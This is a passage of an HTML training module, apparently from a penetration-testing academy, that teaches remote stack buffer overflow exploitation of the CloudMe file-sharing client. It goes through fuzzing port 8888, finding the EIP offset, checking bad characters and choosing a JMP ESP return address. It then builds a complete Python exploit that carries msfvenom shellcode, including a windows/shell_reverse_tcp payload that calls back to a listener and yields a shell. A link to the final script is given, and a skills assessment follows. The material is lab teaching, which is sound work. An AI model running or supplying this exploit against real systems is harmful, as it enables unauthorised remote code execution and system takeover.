+<h2 id="section-8-h2-1" class="anchored">Debugging A Remote Program</h2>
+<p>Whether we are debugging a local program or one that listens for remote connections, we will have to install and debug it locally on our Windows VM. Once our exploit is fully developed, we can then run it on the remote service without needing local access. If done correctly, the exploit should work, as we will see later.</p>
+<p>This time, we will be debugging a program called <code>CloudMe</code>, an end-user tool for a file sharing service, found on the Desktop of the Windows VM below. As a file-sharing service, this tool listens on a port for any updates from the file server. We can see this if the tool is running, and we list
+listening ports in <code>Powershell</code>:</p>
+<div class="code-block"><div class="code-head"><span>powershell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-powershell"><span class="hljs-built_in">PS</span> C:\htb&gt; netstat <span class="hljs-literal">-a</span>
+
+...SNIP...
+TCP    <span class="hljs-number">0.0</span>.<span class="hljs-number">0.0</span>:<span class="hljs-number">8888</span>           <span class="hljs-number">0.0</span>.<span class="hljs-number">0.0</span>:<span class="hljs-number">0</span>              LISTENING
+[<span class="hljs-type">CloudMe.exe</span>]
+</code></pre></div><p>As we can see, the service is listening on port <code>8888</code>, and it has also established a connection to a remote server. We can use the <code>netcat</code> program on the Desktop to interact with this port and see if it accepts any parameters:</p>
+<div class="code-block"><div class="code-head"><span>powershell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-powershell"><span class="hljs-built_in">PS</span> C:\Users\htb<span class="hljs-literal">-student</span>\Desktop&gt; .\nc.exe <span class="hljs-number">127.0</span>.<span class="hljs-number">0.1</span> <span class="hljs-number">8888</span>
+?
+<span class="hljs-built_in">PS</span> C:\Users\htb<span class="hljs-literal">-student</span>\Desktop&gt; .\nc.exe <span class="hljs-number">127.0</span>.<span class="hljs-number">0.1</span> <span class="hljs-number">8888</span>
+help
+</code></pre></div><p>We try sending a few parameters, and it closes the connections without providing us with any output. So, let's try to debug it and fuzz it with large strings to see how it would handle them.</p>
+<p>To debug a program that listens on a remote port, we will follow the same process we did earlier in the module, run the program, and attach to or open it directly in <code>x32dbg</code>. If you have not yet disabled all breakpoints in <code>x32dbg</code>, you should, as this program contains many breakpoints. Refer to the <code>Fuzzing</code> section to see how to do so.</p>
+<hr>
+<h2 id="section-8-h2-2" class="anchored">Fuzzing Remote Port</h2>
+<p>Once our program is running and we are attached to it through <code>x32dbg</code>, we can start fuzzing it and try to crash it. Unlike local fuzzing, where we wrote our payloads into a file and then opened the file in our application or manually copied our payload into a text field in the program, with remote fuzzing, we can automate this process through our Python exploit.</p>
+<p>We'll create a new script called <code>win32bof_exploit_remote.py</code> and start by adding a couple of variables for <code>IP</code> and <code>port</code>, such that we can easily change them if we want to use the script on another server. Then, we will write our fuzzing function <code>def fuzz():</code>. We want to send increments of large strings, starting from <code>500</code> bytes long and incrementing by <code>500</code> at each iteration, until we send a long enough string that crashes the program. To accomplish this, we'll loop in a range from <code>0</code> to <code>10,000</code> with increments of <code>500</code>, as follows:</p>
+<div class="code-block"><div class="code-head"><span>python</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-python"><span class="hljs-keyword">import</span> socket
+<span class="hljs-keyword">from</span> struct <span class="hljs-keyword">import</span> pack
+
+IP = <span class="hljs-string">"127.0.0.1"</span>
+port = <span class="hljs-number">8888</span>
+
+<span class="hljs-keyword">def</span> <span class="hljs-title function_">fuzz</span>():
+    <span class="hljs-keyword">for</span> i <span class="hljs-keyword">in</span> <span class="hljs-built_in">range</span>(<span class="hljs-number">0</span>,<span class="hljs-number">10000</span>,<span class="hljs-number">500</span>):
+        buffer = <span class="hljs-string">b"A"</span>*i
+        <span class="hljs-built_in">print</span>(<span class="hljs-string">"Fuzzing %s bytes"</span> % i)
+</code></pre></div><p>The print statement helps us know the current fuzzing buffer size so that when the program eventually crashes, we know what length caused it to crash.</p>
+<p>Next, we need to connect to the port each time and send our payload to it. To do so, we have to import the <code>socket</code> library as we did at the beginning of our code above, and then establish a connection to the port with the <code>connect</code> function, as follows:</p>
+<div class="code-block"><div class="code-head"><span>python</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-python">        s = socket.<span class="hljs-title function_ invoke__">socket</span>(socket.<span class="hljs-property">AF_INET</span>, socket.<span class="hljs-property">SOCK_STREAM</span>)
+        s.<span class="hljs-title function_ invoke__">connect</span>((IP, port))
+</code></pre></div><p>With that, we should be ready to send our buffer, which we can do through <code>s.send(buffer)</code>. We will also need to wrap our loop in a <code>try/except</code> block, so that we can stop the execution when the program crashes and does not accept connections anymore. Our final <code>fuzz()</code> function should look as follows:</p>
+<div class="code-block"><div class="code-head"><span>python</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-python"><span class="hljs-keyword">def</span> <span class="hljs-title function_">fuzz</span>():
+    <span class="hljs-keyword">try</span>:
+        <span class="hljs-keyword">for</span> i <span class="hljs-keyword">in</span> <span class="hljs-built_in">range</span>(<span class="hljs-number">0</span>,<span class="hljs-number">10000</span>,<span class="hljs-number">500</span>):
+            buffer = <span class="hljs-string">b"A"</span>*i
+            <span class="hljs-built_in">print</span>(<span class="hljs-string">"Fuzzing %s bytes"</span> % i)
+            s = socket.<span class="hljs-title function_ invoke__">socket</span>(socket.<span class="hljs-property">AF_INET</span>, socket.<span class="hljs-property">SOCK_STREAM</span>)
+            s.<span class="hljs-title function_ invoke__">connect</span>((IP, port))
+            s.<span class="hljs-title function_ invoke__">send</span>(buffer)
+            s.<span class="hljs-title function_ invoke__">close</span>()
+    <span class="hljs-keyword">except</span>:
+        <span class="hljs-built_in">print</span>(<span class="hljs-string">"Could not establish a connection"</span>)
+
+fuzz()
+</code></pre></div><div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0">Note: In our case, the program is closing the connection after each input, as we saw earlier, so we are establishing a new connection at each loop iteration. If we could persist the connection, like an ftp or email client, it would be better to establish the connection before the loop, and then loop the <code>s.send(buffer)</code> function.</p>
+    </div>
+</div>
+<div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0">Tip: As our server is vulnerable at the entry point after establishing the connection, we are directly sending our payload. It is also possible to interact with the server and pass data like login credentials or certain parameters to reach the vulnerable function, by using <code>send</code> and <code>recv</code>. You can read more about <code>socket</code> functions in the <a href="https://docs.python.org/3/library/socket.html" target="_blank" rel="noopener noreferrer">Official Documentation</a>.</p>
+    </div>
+</div>
+<p>We run our script and see the following:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">Fuzzing 0 bytes
+Fuzzing 500 bytes
+...SNIP...
+Fuzzing 9000 bytes
+Fuzzing 9500 bytes
+</code></pre></div><p>We see that the entire script ran without crashing the listening services, as port <code>8888</code> was still listening throughout our fuzzing. However, if we check our <code>x32dbg</code> debugger, we see that the front-end <code>cloudme</code> program crashed, and its <code>EIP</code> was overwritten with our <code>A</code>'s buffer:</p>
+<p><img class="md-image" src="../../assets/media/b5/b507b52f9593d4aa.webp" alt="Registers EAX to EDI with values, EIP highlighted as 41414141." width="494" height="195" loading="lazy" decoding="async" data-full="../../assets/media/b5/b507b52f9593d4aa.webp" data-caption="Registers EAX to EDI with values, EIP highlighted as 41414141."></p>
+<p>This indicates that the actual listening service may not be vulnerable since our input never crashes it. However, the front-end program must also be processing this input (e.g., for syncing files), and it is vulnerable to a buffer overflow, which we can exploit through the listening service. This is a unique case that shows that if an input is processed at multiple locations/programs, we must be sure to debug all of them, as only one of them may be vulnerable.</p>
+<hr>
+<h2 id="section-8-h2-3" class="anchored">Gradual Fuzzing</h2>
+<p>We face the issue here because our program never stops sending payloads since the listening service never crashes. So, how would we be able to know at which buffer length the program crashed?</p>
+<p>We can gradually send our buffer by adding a <code>breakpoint()</code> after <code>s.send(buffer)</code>, such that when we can manually continue by hitting <code>c</code>, we can see whether our input crashed the program and overwrote <code>EIP</code>.</p>
+<div class="card bg-light">
+    <div class="card-body">
+	  <p class="mb-0">Tip: You can have both <code>x32dbg</code> and the python IDLE side-by-side, so that you can immediately notice when the program crashes.</p>
+    </div>
+</div>
+<p>So, we will add our breakpoint to our exploit, restart the program in <code>x32dbg</code>, and start gradually fuzzing the program:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">Fuzzing 0 bytes
+<span class="hljs-meta prompt_">&gt; </span><span class="language-bash">c:\<span class="hljs-built_in">users</span>\htb-student\desktop\win32bof_exploit_remote.py(13)fuzz()</span>
+<span class="hljs-meta prompt_">-&gt; </span><span class="language-bash">s.send(buffer)</span>
+(Pdb) c
+Fuzzing 500 bytes
+<span class="hljs-meta prompt_">&gt; </span><span class="language-bash">c:\<span class="hljs-built_in">users</span>\htb-student\desktop\win32bof_exploit_remote.py(12)fuzz()</span>
+<span class="hljs-meta prompt_">-&gt; </span><span class="language-bash">breakpoint()</span>
+(Pdb) c
+Fuzzing 1000 bytes
+<span class="hljs-meta prompt_">&gt; </span><span class="language-bash">c:\<span class="hljs-built_in">users</span>\htb-student\desktop\win32bof_exploit_remote.py(13)fuzz()</span>
+<span class="hljs-meta prompt_">-&gt; </span><span class="language-bash">s.send(buffer)</span>
+(Pdb) c
+Fuzzing 1500 bytes
+<span class="hljs-meta prompt_">&gt; </span><span class="language-bash">c:\<span class="hljs-built_in">users</span>\htb-student\desktop\win32bof_exploit_remote.py(12)fuzz()</span>
+<span class="hljs-meta prompt_">-&gt; </span><span class="language-bash">breakpoint()</span>
+(Pdb) c
+...
+</code></pre></div><p>Once the program crashes and <code>EIP</code> gets overwritten, we know that the last amount of bytes we sent is what crashed the program and that the program is vulnerable to a buffer overflow.</p>
+<p>In the next section, we'll continue with the remaining steps we previously followed to exploit buffer overflow vulnerability.</p>
+</div></section>
+<section class="lesson" id="section-9" data-section="9"><div class="lesson-kicker">Bagian 09</div><h1>Building a Remote Exploit<a class="anchor" href="#section-9" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>After fuzzing the listening port, the remaining buffer overflow identification and exploitation steps should be largely the same as local buffer overflow exploitation. The main steps we followed in previous sections were:</p>
+<ol>
+<li>Fuzzing Parameters</li>
+<li>Controlling EIP</li>
+<li>Identifying Bad Characters</li>
+<li>Finding a Return Instruction</li>
+<li>Jumping to Shellcode</li>
+</ol>
+<p>With fuzzing complete, we'll go through the remaining steps in this section until we can successfully exploit the buffer overflow vulnerability.</p>
+<hr>
+<h2 id="section-9-h2-1" class="anchored">Controlling EIP</h2>
+<p>We'll start by creating a unique pattern <code>2000</code> bytes long, using <code>ERC --pattern c 2000</code> as we previously did:
+<img class="md-image" src="../../assets/media/ae/ae417a5cc6f49b6d.webp" alt="ASCII pattern with command: ERC --pattern c 2000." width="931" height="193" loading="lazy" decoding="async" data-full="../../assets/media/ae/ae417a5cc6f49b6d.webp" data-caption="ASCII pattern with command: ERC --pattern c 2000."></p>
+<p>Now we start writing our <code>eip_offset()</code> function. We'll add our <code>pattern</code> variable like with the pattern under <code>Ascii</code> in the <code>Pattern_Create_1.txt</code> file created on our desktop, like we did with our previous exploit. After that, to send our pattern, we can use the same code we used to fuzz the port:</p>
+<div class="code-block"><div class="code-head"><span>python</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-python"><span class="hljs-keyword">def</span> <span class="hljs-title function_">eip_offset</span>():
+    pattern = <span class="hljs-built_in">bytes</span>(<span class="hljs-string">"Aa0Aa1Aa2Aa3Aa4Aa5Aa6Aa7Aa8Aa9Ab0Ab1Ab2Ab3Ab4Ab5Ab6Ab7Ab8Ab9Ac0Ac1Ac2Ac3Ac4Ac5Ac6Ac7Ac8Ac"</span>
+                    ...<span class="hljs-property">SNIP</span>...
+                    <span class="hljs-string">"5Cm6Cm7Cm8Cm9Cn0Cn1Cn2Cn3Cn4Cn5Cn6Cn7Cn8Cn9Co0Co1Co2Co3Co4Co5Co"</span>, <span class="hljs-string">"utf-8"</span>)
+
+    s = socket.<span class="hljs-title function_ invoke__">socket</span>(socket.<span class="hljs-property">AF_INET</span>, socket.<span class="hljs-property">SOCK_STREAM</span>)
+    s.<span class="hljs-title function_ invoke__">connect</span>((IP, port))
+    s.<span class="hljs-title function_ invoke__">send</span>(pattern)
+    s.<span class="hljs-title function_ invoke__">close</span>()
+
+eip_offset()
+</code></pre></div><p>Once our <code>eip_offset()</code> function is ready, we can restart our program in <code>x32dbg</code> and run our code, and our program should crash, and we should see <code>EIP</code> overwritten with our pattern as <code>316A4230</code>:
+<img class="md-image" src="../../assets/media/aa/aa756fea8fb6a3e4.webp" alt="Registers EAX to EDI with values, EIP highlighted as 316A4230." width="498" height="198" loading="lazy" decoding="async" data-full="../../assets/media/aa/aa756fea8fb6a3e4.webp" data-caption="Registers EAX to EDI with values, EIP highlighted as 316A4230."></p>
+<p>Now we can use <code>ERC --pattern o 1jB0</code> to calculate the exact offset, which is found at <code>1052</code> bytes:</p>
+<p><img class="md-image" src="../../assets/media/e2/e28892c14b9a28ac.webp" alt="ERC pattern command output: Value reversed at position 1052. Command: ERC --pattern o 1jB0." width="723" height="102" loading="lazy" decoding="async" data-full="../../assets/media/e2/e28892c14b9a28ac.webp" data-caption="ERC pattern command output: Value reversed at position 1052. Command: ERC --pattern o 1jB0."></p>
+<p>Now to ensure that we can control the exact value at <code>EIP</code>, we'll use the same <code>eip_control()</code> function from our previous exploit (while changing <code>offset</code>), but with using <code>socket</code> to send our payload instead of writing it to a file:</p>
+<div class="code-block"><div class="code-head"><span>python</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-python"><span class="hljs-keyword">def</span> <span class="hljs-title function_">eip_control</span>():
+    offset = <span class="hljs-number">1052</span>
+    buffer = <span class="hljs-string">b"A"</span>*offset
+    eip = <span class="hljs-string">b"B"</span>*<span class="hljs-number">4</span>
+    payload = buffer + eip
+
+    s = socket.<span class="hljs-title function_ invoke__">socket</span>(socket.<span class="hljs-property">AF_INET</span>, socket.<span class="hljs-property">SOCK_STREAM</span>)
+    s.<span class="hljs-title function_ invoke__">connect</span>((IP, port))
+    s.<span class="hljs-title function_ invoke__">send</span>(payload)
+    s.<span class="hljs-title function_ invoke__">close</span>()
+
+eip_control()
+</code></pre></div><p>We'll once again restart our program and run our exploit, and we can confirm that we control <code>EIP</code> as we overwrote <code>EIP</code> with 4 <code>B</code>'s:
+<img class="md-image" src="../../assets/media/76/76d51a6cab4e70c0.webp" alt="Registers EAX to EDI with values, EIP highlighted as 42424242." width="494" height="196" loading="lazy" decoding="async" data-full="../../assets/media/76/76d51a6cab4e70c0.webp" data-caption="Registers EAX to EDI with values, EIP highlighted as 42424242."></p>
+<hr>
+<h2 id="section-9-h2-2" class="anchored">Identifying Bad Characters</h2>
+<p>Our next step is to identify whether we should avoid using any bad characters in our input. We can start by running <code>ERC --bytearray</code> in <code>x32dbg</code> to create our <code>ByteArray_1.bin</code> file. Then we can copy the same <code>bad_chars()</code> functions from our previous exploit, and once again change from writing the payload to a file to sending it to the port:</p>
+<div class="code-block"><div class="code-head"><span>python</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-python"><span class="hljs-keyword">def</span> <span class="hljs-title function_">bad_chars</span>():
+    all_chars = <span class="hljs-built_in">bytes</span>([
+        <span class="hljs-number">0x00</span>, <span class="hljs-number">0x01</span>, <span class="hljs-number">0x02</span>, <span class="hljs-number">0x03</span>, <span class="hljs-number">0x04</span>, <span class="hljs-number">0x05</span>, <span class="hljs-number">0x06</span>, <span class="hljs-number">0x07</span>,
+        ...<span class="hljs-property">SNIP</span>...
+        <span class="hljs-number">0xF8</span>, <span class="hljs-number">0xF9</span>, <span class="hljs-number">0xFA</span>, <span class="hljs-number">0xFB</span>, <span class="hljs-number">0xFC</span>, <span class="hljs-number">0xFD</span>, <span class="hljs-number">0xFE</span>, <span class="hljs-number">0xFF</span>
+    ])
+
+    offset = <span class="hljs-number">1052</span>
+    buffer = <span class="hljs-string">b"A"</span>*offset
+    eip = <span class="hljs-string">b"B"</span>*<span class="hljs-number">4</span>
+    payload = buffer + eip + all_chars
+
+    s = socket.<span class="hljs-title function_ invoke__">socket</span>(socket.<span class="hljs-property">AF_INET</span>, socket.<span class="hljs-property">SOCK_STREAM</span>)
+    s.<span class="hljs-title function_ invoke__">connect</span>((IP, port))
+    s.<span class="hljs-title function_ invoke__">send</span>(payload)
+    s.<span class="hljs-title function_ invoke__">close</span>()
+
+bad_chars()
+</code></pre></div><p>Once we restart our program in <code>x32dbg</code> and run our exploit, we can use <code>ERC --compare</code> to compare the bytes at the <code>ESP</code> address with the <code>ByteArray_1.bin</code> file:
+<img class="md-image" src="../../assets/media/3e/3e5e236e56b8d39b.webp" alt="Comparing memory region at 0xA3AA30 with file bytes, showing matches. Command: ERC --compare 00A3AA30 C:\Users\htb-student\Desktop\ByteArray_1.bin." width="1073" height="290" loading="lazy" decoding="async" data-full="../../assets/media/3e/3e5e236e56b8d39b.webp" data-caption="Comparing memory region at 0xA3AA30 with file bytes, showing matches. Command: ERC --compare 00A3AA30 C:\Users\htb-student\Desktop\ByteArray_1.bin."></p>
+<p>As we can see, all of the bytes match between memory and <code>ByteArray_1.bin</code>, which means that this program does not have any bad characters.</p>
+<hr>
+<h2 id="section-9-h2-3" class="anchored">Finding a Return Instruction</h2>
+<p>Now that we have control over <code>EIP</code> and know which bad characters to avoid in our payload, we need to find an instruction to execute the payload we will place on the stack. Once again, since this program does not have any bad characters, we can use the <code>ESP</code> address as our return address. (Try to exploit the program by using <code>ESP</code> as the return address).</p>
+<p>However, we will prefer using an address of an instruction built within the program to ensure it will run on any system, as these instructions will be the same on any system. So, we'll first get a list of modules and libraries loaded by the program, and we will only consider ones that have <code>False</code> for all protections, which are the following:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">------------------------------------------------------------------------------------------------------------------------ 
+Process Name: CloudMe Modules total: 79 
+------------------------------------------------------------------------------------------------------------------------ 
+ Base          | Entry point   | Size      | Rebase   | SafeSEH  | ASLR    | NXCompat | OS DLL  | Version, Name and Path 
+------------------------------------------------------------------------------------------------------------------------ 
+ 0x400000        0x14c0          0x431000    False      False      False      False      False      C:\Users\htb-student\AppData\Local\Programs\CloudMe\CloudMe\CloudMe.exe 
+ 0x61b40000      0x1410          0x5f6000    False      False      False      False      False      5.9.0.0;C:\Users\htb-student\AppData\Local\Programs\CloudMe\CloudMe\Qt5Gui.dll 
+ 0x69900000      0x1410          0x1c1000    False      False      False      False      False      5.9.0.0;C:\Users\htb-student\AppData\Local\Programs\CloudMe\CloudMe\Qt5Network.dll 
+ 0x6d9c0000      0x1410          0x4c000     False      False      False      False      False      5.9.0.0;C:\Users\htb-student\AppData\Local\Programs\CloudMe\CloudMe\Qt5Sql.dll 
+ 0x66e00000      0x1410          0x3d000     False      False      False      False      False      5.9.0.0;C:\Users\htb-student\AppData\Local\Programs\CloudMe\CloudMe\Qt5Xml.dll 
+ 0x6eb40000      0x1410          0x24000     False      False      False      False      False      C:\Users\htb-student\AppData\Local\Programs\CloudMe\CloudMe\libgcc_s_dw2-1.dll 
+ 0x6fe40000      0x1410          0x17e000    False      False      False      False      False      C:\Users\htb-student\AppData\Local\Programs\CloudMe\CloudMe\libstdc++-6.dll 
+ 0x64b40000      0x1410          0x1b000     False      False      False      False      False      1,;WinPthreadGC;C:\Users\htb-student\AppData\Local\Programs\CloudMe\CloudMe\libwinpthread-1.dll 
+ 0x6aa80000      0x1410          0x1b7000    False      False      False      False      False      5.9.0.0;C:\Users\htb-student\AppData\Local\Programs\CloudMe\CloudMe\platforms\qwindows.dll 
+</code></pre></div><p>As we can see, there are several libraries loaded by the program with no memory protections, including the <code>CloudMe.exe</code> program itself. To search all of them for <code>JMP ESP</code>, we can go to the <code>CPU</code> tab and right-click then select <code>Search For&gt;All Modules&gt;Command</code>, and enter the <code>JMP ESP</code>, and we will get a list of <code>JMP ESP</code> instructions in loaded modules:
+<img class="md-image" src="../../assets/media/d3/d3b2ac8514d54e5e.webp" alt="Disassembly showing 'jmp esp' at addresses 0069D2E5, 006B2ABD, 006BDA22, 006C977D." width="552" height="119" loading="lazy" decoding="async" data-full="../../assets/media/d3/d3b2ac8514d54e5e.webp" data-caption="Disassembly showing 'jmp esp' at addresses 0069D2E5, 006B2ABD, 006BDA22, 006C977D."></p>
+<p>If we had not found any results, we could search for the <code>FFE4</code> pattern in the entire module or all modules, as was shown in an earlier section. We can also look for other useful instructions, like <code>54C3</code>. In our case, after double-clicking on the first result to ensure it is indeed <code>JMP ESP</code>, we can copy the address <code>0069D2E5</code> and use it in our exploit. (Try to find other instructions and use them as the return address).</p>
+<hr>
+<h2 id="section-9-h2-4" class="anchored">Jumping to Shellcode</h2>
+<p>Our final step is to exploit the program, so we'll start by creating our shellcode with <code>msfvenom</code> to open <code>calc.exe</code> as proof of successful exploitation:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">msfvenom -p 'windows/exec' CMD='calc.exe' -f 'python'
+
+...SNIP...
+buf =  b""
+buf += b"\xfc\xe8\x82\x00\x00\x00\x60\x89\xe5\x31\xc0\x64\x8b"
+buf += b"\x50\x30\x8b\x52\x0c\x8b\x52\x14\x8b\x72\x28\x0f\xb7"
+buf += b"\x4a\x26\x31\xff\xac\x3c\x61\x7c\x02\x2c\x20\xc1\xcf"
+...SNIP...
+</code></pre></div><p>Now to create our final <code>exploit()</code> function, we'll first add the above output, and will use the same <code>payload</code> from our previous exploit (while changing <code>offset</code> and address in <code>eip</code>). Finally, we will use the same code from <code>bad_chars()</code> to send our payload to the port:</p>
+<div class="code-block"><div class="code-head"><span>python</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-python"><span class="hljs-keyword">def</span> <span class="hljs-title function_">exploit</span>():
+    <span class="hljs-comment"># msfvenom -p 'windows/exec' CMD='calc.exe' -f 'python'</span>
+    buf = <span class="hljs-string">b""</span>
+    ...<span class="hljs-property">SNIP</span>...
+    buf += <span class="hljs-string">b"\xff\xd5\x63\x61\x6c\x63\x2e\x65\x78\x65\x00"</span>
+
+    offset = <span class="hljs-number">1052</span>
+    buffer = <span class="hljs-string">b"A"</span>*offset
+    eip = pack(<span class="hljs-string">'&lt;L'</span>, <span class="hljs-number">0x0069D2E5</span>)
+    nop = <span class="hljs-string">b"\x90"</span>*<span class="hljs-number">32</span>
+    payload = buffer + eip + nop + buf
+
+    s = socket.<span class="hljs-title function_ invoke__">socket</span>(socket.<span class="hljs-property">AF_INET</span>, socket.<span class="hljs-property">SOCK_STREAM</span>)
+    s.<span class="hljs-title function_ invoke__">connect</span>((IP, port))
+    s.<span class="hljs-title function_ invoke__">send</span>(payload)
+    s.<span class="hljs-title function_ invoke__">close</span>()
+
+exploit()
+</code></pre></div><p>Finally, we can run <code>CloudMe</code> (not necessarily in <code>x32dbg</code>) and run our exploit, and we should see it crash, and a calculator should pop open.</p>
+</div></section>
+<section class="lesson" id="section-10" data-section="10"><div class="lesson-kicker">Bagian 10</div><h1>Remote Exploitation<a class="anchor" href="#section-10" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>As we have built and tested our exploit, we can now try running it on a real remote server. We can use the same exploit on the real target, and we only need to change the <code>IP</code> and <code>port</code> in our script to aim it at the new target and change the shellcode we use within the script to something that will send us a reverse shell.</p>
+<hr>
+<h2 id="section-10-h2-1" class="anchored">Reverse Shell Shellcode</h2>
+<p>First, we need to find our machine's IP, which should be reachable by the remote server (in the same network subnet):</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">ip -4 a
+
+1: lo: &lt;LOOPBACK,UP,LOWER_UP&gt; mtu 65536 qdisc noqueue state UNKNOWN group default qlen 1000
+    ...SNIP...
+2: eth0: &lt;BROADCAST,MULTICAST,UP,LOWER_UP&gt; mtu 1500 qdisc pfifo_fast state UP group default qlen 1000
+    ...SNIP...
+3: eth1: &lt;BROADCAST,MULTICAST,UP,LOWER_UP&gt; mtu 1500 qdisc pfifo_fast state UP group default qlen 1000
+    ...SNIP...
+5: tun0: &lt;POINTOPOINT,MULTICAST,NOARP,UP,LOWER_UP&gt; mtu 1500 qdisc pfifo_fast state UNKNOWN group default qlen 100
+    inet 10.10.15.10/23 brd 10.10.15.255 scope global tun0
+</code></pre></div><p>The IP we will use is <code>tun0</code>'s IP, as our VM is on the same <code>10.10.</code> subnet.</p>
+<div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0">Note: You need to be connected to the VPN to be able to interact with the remote server, so download the VPN key in case you want to run the exploit from your own machine. The PwnBox instance is already connected to the VPN, so you should be able to connect to the remote server.</p>
+    </div>
+</div>
+<p>Next, we will generate the shellcode that will send us a reverse shell, which we can get with the <code>windows/shell_reverse_tcp</code> payload in <code>msfvenom</code>, as follows:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">msfvenom -p 'windows/shell_reverse_tcp' LHOST=10.10.15.10 LPORT=1234 -f 'python'
+
+...SNIP...
+buf =  b""
+buf += b"\xfc\xe8\x82\x00\x00\x00\x60\x89\xe5\x31\xc0\x64\x8b"
+...SNIP...
+</code></pre></div><p>We can modify our exploit by copying the output and using it in the <code>exploit()</code> function for the <code>buf</code> variable.</p>
+<hr>
+<h2 id="section-10-h2-2" class="anchored">Remote Exploitation</h2>
+<p>After that, we can start a <code>netcat</code> listener to receive the reverse shell, as follows:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">nc -lvnp 1234
+
+listening on [any] 1234 ...
+</code></pre></div><p>Once we are listening, we can run our payload with <code>python win32bof_exploit_remote.py</code> and wait for the remote server to send us a reverse shell if our exploitation was successful.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">nc -lvnp 1234
+
+listening on [any] 1234 ...
+connect to [10.10.15.10] from (UNKNOWN) [10.10.10.10] 64539
+Microsoft Windows [Version 10.0.19042.928]
+(c) Microsoft Corporation. All rights reserved.
+
+C:\Users\htb-student\AppData\Local\Programs\CloudMe\CloudMe&gt;whoami
+whoami
+htb-student
+</code></pre></div><p>As we can see, without having local access to the remote server, we successfully exploited the remote service and received a reverse shell. This shows us that if we properly debug the program, we can build and test our exploit locally, then run it on any remote server with the vulnerable program listening for remote connections.</p>
+<div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0">You can download the final exploit code from the following link. Don't forget to rename it from <code>.txt</code> to <code>.py</code>.</p>
+    </div>
+</div>
+<p><a href="https://cdn.services-k8s.prod.aws.htb.systems/content/modules/89/scripts/win32bof_exploit_remote_py.txt" target="_blank" rel="noopener noreferrer">Download win32bof_exploit_remote_py.txt here</a></p>
+</div></section>
+<section class="lesson" id="section-11" data-section="11"><div class="lesson-kicker">Bagian 11</div><h1>Skills Assessment<a class="anchor" href="#section-11" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>You are working for a small software development company, and their latest development project is a small encrypted server they built to exchange information between their team. They task you with performing a security assessment of this software and provide you with a copy of it. You see that the program listens for remote connections on port <code>21449</code>, so you need to fuzz the program to see whether it is vulnerable to any type of buffer overflows.</p>
+<p>Download the attached file in the question below, perform all of the steps you learned in this module to debug the program with <code>x32dbg</code> on the Windows VM you used in the previous sections and write a working remote exploit. Once you have the exploit working on the Windows VM, try running it remotely on the target server to get a reverse shell and read the flag on the Administrator's Desktop.</p>
+<div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0">Note: You need to be connected to the VPN to be able to interact with the remote server, so download the VPN key in case you want to run the exploit from your own machine. The PwnBox instance is already connected to the VPN, so you should be able to connect to the remote server.</p>
+    </div>
+</div>
+<div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0">Tip: If you want to download the <code>assessment.zip</code> file to the Windows VM for debugging, right-click on the button below, and select 'Copy Link', then download it in PwnBox and copy it to the remote server.</p>
+    </div>
+</div>
+</div></section>
+  </article>
+  <aside class="toc" aria-label="Daftar isi modul">
+    <div class="toc-head"><span>Daftar isi</span><span class="toc-count">11 bagian</span></div>
+      <div class="toc-filter"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="11" cy="11" r="7"/><path d="m20 20-4-4"/></svg><input type="search" id="toc-filter" placeholder="Cari bagian…" aria-label="Cari bagian"></div>
